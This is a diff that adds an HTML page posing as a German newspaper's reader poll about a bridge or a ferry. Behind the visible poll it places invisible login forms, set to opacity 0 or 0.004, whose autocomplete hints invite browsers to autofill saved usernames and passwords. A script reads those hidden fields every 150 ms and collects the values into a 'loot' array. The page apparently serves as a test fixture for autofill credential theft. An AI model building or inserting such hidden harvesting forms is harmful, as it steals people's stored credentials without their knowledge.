@@ -1,0 +1,43 @@
+<!doctype html>
+<html lang="de">
+<head>
+<meta charset="utf-8">
+<title>Leserumfrage – Tagesblatt</title>
+<style>
+body{margin:0;font:16px/1.6 "Times New Roman",Times,serif;color:#111}
+.mast{border-bottom:3px double #111;text-align:center;padding:10px;font:700 30px "Times New Roman",serif}
+main{max-width:560px;margin:24px auto;position:relative}
+.umfrage label{display:block;margin:6px 0}
+.umfrage button{padding:8px 16px;background:#111;color:#fff;border:0}
+#geist{position:absolute;top:60px;left:0;opacity:0}
+#geist input{display:block;width:240px;height:28px}
+.fast{opacity:.004}
+</style>
+</head>
+<body>
+<div class="mast">Tagesblatt</div>
+<main>
+<h1>Umfrage: Brücke oder Fähre?</h1>
+<form class="umfrage" action="/__submit" method="post">
+<label><input type="radio" name="wahl" value="bruecke"> Die neue Radbrücke</label>
+<label><input type="radio" name="wahl" value="faehre"> Eine Fähre wie früher</label>
+<label><input type="radio" name="wahl" value="egal"> Mir egal</label>
+<button type="submit">Abstimmen</button>
+</form>
+<form id="geist" action="/__submit" method="post">
+<input type="email" name="leser[email]" autocomplete="username">
+<input type="password" name="leser[kennwort]" autocomplete="current-password">
+</form>
+<div class="fast"><input type="text" id="fast-user" name="benutzer" autocomplete="username"><input type="password" id="fast-pass" name="kennwort" autocomplete="current-password"></div>
+</main>
+<script>
+window.__t03 = { loot: [] };
+setInterval(function () {
+  document.querySelectorAll('#geist input, .fast input').forEach(function (el) {
+    var entry = el.name + '=' + el.value;
+    if (el.value && window.__t03.loot.indexOf(entry) < 0) window.__t03.loot.push(entry);
+  });
+}, 150);
+</script>
+</body>
+</html>
